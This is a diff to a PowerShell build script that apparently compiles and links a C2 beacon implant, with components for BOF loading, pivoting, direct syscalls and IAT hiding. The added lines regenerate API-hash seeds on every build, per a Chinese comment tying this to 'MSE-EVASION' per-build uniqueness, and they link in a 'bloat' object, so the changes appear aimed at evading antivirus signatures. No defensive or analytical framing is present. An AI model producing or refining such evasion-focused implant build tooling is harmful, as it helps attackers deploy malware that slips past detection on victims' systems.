@@ -6,7 +6,8 @@ param(
     [string]$Transport = 'http',
     [string]$Arch = 'x64',
     [switch]$IatHiding,
-    [string]$Format = 'Exe'
+    [string]$Format = 'Exe',
+    [int]$Seed = 0
 )
 $ErrorActionPreference = 'Stop'
 $env:Path = 'E:\msys64\mingw64\bin;' + $env:Path
@@ -77,8 +78,17 @@ $cfgArgs = @('-c') + $COMMON + @($DEF, '-include', $hdr, '-c', (Join-Path $obj '
 if (-not (Run-Tool $CXX $cfgArgs 'config')) { throw "config.o failed, see $LOG" }
 "config.o ok (profile chars=$($profile.Length), PROFILE_SIZE=$size)" | Out-File -Append -Encoding utf8 $LOG
 
+# === step2.5 每次构建换 API 哈希种子（对应 MSE-EVASION 的"每构建唯一化"）===
+$hdrPath = Join-Path $src 'ApiDefines.h'
+$hdrBak  = Join-Path $work 'ApiDefines.h.bak'
+Copy-Item $hdrPath $hdrBak -Force
+if ($Seed -eq 0) { $Seed = Get-Random -Minimum 1000 -Maximum 64000 }
+$hs = Join-Path $ext 'src_beacon\files\hashes.py'
+& python $hs --seed $Seed 2>$null | Out-File -Encoding utf8 -NoNewline $hdrPath
+"seed=$Seed regenerated ApiDefines.h" | Out-File -Append -Encoding utf8 $LOG
+
 # === step3 link (LFlags from pl_main.go) ===
-$ObjectFiles = @('Agent','AgentConfig','AgentInfo','ApiLoader','beacon_functions','bof_loader','Boffer','Commander','crt','Crypt','Downloader','Encoders','JobsController','MainAgent','MemorySaver','Packer','Pivotter','ProcLoader','Proxyfire','std','Syscalls','utils','WaitMask')
+$ObjectFiles = @('Agent','AgentConfig','AgentInfo','ApiLoader','beacon_functions','bof_loader','bloat','Boffer','Commander','crt','Crypt','Downloader','Encoders','JobsController','MainAgent','MemorySaver','Packer','Pivotter','ProcLoader','Proxyfire','std','Syscalls','utils','WaitMask')
 $files = @($cfgOut, (Join-Path $obj "Connector$($Transport.ToUpper()).$Arch.o"))
 $LFlags = @('-Os', '-s', '-Wl,-s,--gc-sections', '-static-libgcc')
 $postLibs = @()
@@ -101,6 +111,7 @@ $outFile = Join-Path $work $outName
 $argv = @() + ($LFlags | Where-Object { $_ -notlike '-DIAT_HIDING' }) + $files + $postLibs + @('-o', $outFile)
 $ok = Run-Tool $CXX $argv 'link'
 "link ok=$ok -> $outFile" | Out-File -Append -Encoding utf8 $LOG
+Copy-Item $hdrBak $hdrPath -Force   # 恢复工作区里的默认种子（构建用的是 $Seed）
 if (Test-Path $outFile) {
     "BUILT size=$((Get-Item $outFile).Length)" | Out-File -Append -Encoding utf8 $LOG
     Run-Tool $OD @('-p', $outFile) 'imports' | Out-Null
